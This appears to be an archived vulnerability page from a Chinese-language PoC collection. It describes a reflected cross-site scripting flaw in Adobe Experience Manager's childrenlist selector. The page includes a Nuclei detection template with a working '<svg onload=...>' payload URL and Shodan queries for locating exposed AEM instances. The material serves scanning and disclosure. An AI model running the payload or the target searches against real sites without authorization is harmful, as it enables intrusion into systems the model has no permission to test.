@@ -1,0 +1,94 @@
+---
+title: 'aem-xss-childlist-selector: Adobe Experience Manager - Cross-Site Scripting'
+cve: ''
+severity: 高危
+type: ''
+product: Adobe Experience Manager
+published: '2025-08-01'
+poc: Public
+language: yaml
+source: https://github.com/projectdiscovery/nuclei-templates/blob/main/http/misconfiguration/aem/aem-xss-childlist-selector.yaml
+biupoc_url: https://poc.biu.life/ti/MpiOZs-vmsKulE8ByrzF7zWBbxPHgUB9HBh-Wz1QfIeOWeX5RHgDos_Xqwpb4MvBjjASdIHq47gAafnf7qYDCGrZssMasPfXnAGj0q9NWEAPTEpxsiA6oGnvSmbMCGc
+references:
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/misconfiguration/aem/aem-xss-childlist-selector.yaml
+- https://hackerone.com/reports/1842801
+- https://github.com/Cappricio-Securities/aem-xss
+- https://experienceleaguecommunities.adobe.com/adobe-experience-manager-sites-8/how-to-prevent-xdd-attack-to-childlist-selector-in-aem-29170
+- https://github.com/projectdiscovery/nuclei-templates/issues/4262
+---
+
+# aem-xss-childlist-selector: Adobe Experience Manager - Cross-Site Scripting
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/MpiOZs-vmsKulE8ByrzF7zWBbxPHgUB9HBh-Wz1QfIeOWeX5RHgDos_Xqwpb4MvBjjASdIHq47gAafnf7qYDCGrZssMasPfXnAGj0q9NWEAPTEpxsiA6oGnvSmbMCGc) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：高危
+- **影响产品**：Adobe Experience Manager
+- **收录日期**：2025-08-01
+- **PoC 状态**：Public
+
+## 描述
+
+Adobe Experience Manager contains a cross-site scripting vulnerability via requests using the selector childlist when the dispatcher does not respect the content-type responded by AEM and flips from application/json to text/html. As a consequence, the reflected suffix is executed and interpreted in the browser.
+
+## PoC
+
+```yaml
+id: aem-xss-childlist-selector
+
+info:
+  name: Adobe Experience Manager - Cross-Site Scripting
+  author: dhiyaneshDk
+  severity: high
+  description: |
+    Adobe Experience Manager contains a cross-site scripting vulnerability via requests using the selector childlist when the dispatcher does not respect the content-type responded by AEM and flips from application/json to text/html. As a consequence, the reflected suffix is executed and interpreted in the browser.
+  reference:
+    - https://github.com/thomashartm/burp-aem-scanner/blob/master/src/main/java/burp/actions/xss/FlippingTypeWithChildrenlistSelector.java
+    - https://cystack.net/en/plugins/cystack.remote.aem_childlist_selector_xss
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+    cvss-score: 7.2
+    cwe-id: CWE-79,CWE-83
+  metadata:
+    max-request: 1
+    shodan-query:
+      - http.title:"AEM Sign In"
+      - http.component:"Adobe Experience Manager"
+  tags: xss,aem,adobe,misconfig,vuln
+
+http:
+  - method: GET
+    path:
+      - '{{BaseURL}}/etc/designs/xh1x.childrenlist.json//<svg onload=alert(document.domain)>.html'
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        words:
+          - '<svg onload=alert(document.domain)>'
+          - '{"path":"/etc/designs/xh1x.childrenlist.json'
+        condition: and
+
+      - type: word
+        part: header
+        words:
+          - text/html
+
+      - type: status
+        status:
+          - 200
+# digest: 4a0a0047304502207191e52ba50c992991fc74bc25dbf9dfc6c2b7b8cc26c6da3656140751a9b227022100bf6709cd32fdf95f27f9d3bbb69ddccc858079e8749b4a1bbef0220d62b4725c:922c64590222798bb761d5b6d8e72950
+```
+
+独立文件：[`pocs/2025/2025_aem-xss-childlist-selector-adobe-experience-manager-cross-site-scripting.yaml`](../../pocs/2025/2025_aem-xss-childlist-selector-adobe-experience-manager-cross-site-scripting.yaml)
+
+
+## 参考链接
+
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/misconfiguration/aem/aem-xss-childlist-selector.yaml
+- https://hackerone.com/reports/1842801
+- https://github.com/Cappricio-Securities/aem-xss
+- https://experienceleaguecommunities.adobe.com/adobe-experience-manager-sites-8/how-to-prevent-xdd-attack-to-childlist-selector-in-aem-29170
+- https://github.com/projectdiscovery/nuclei-templates/issues/4262
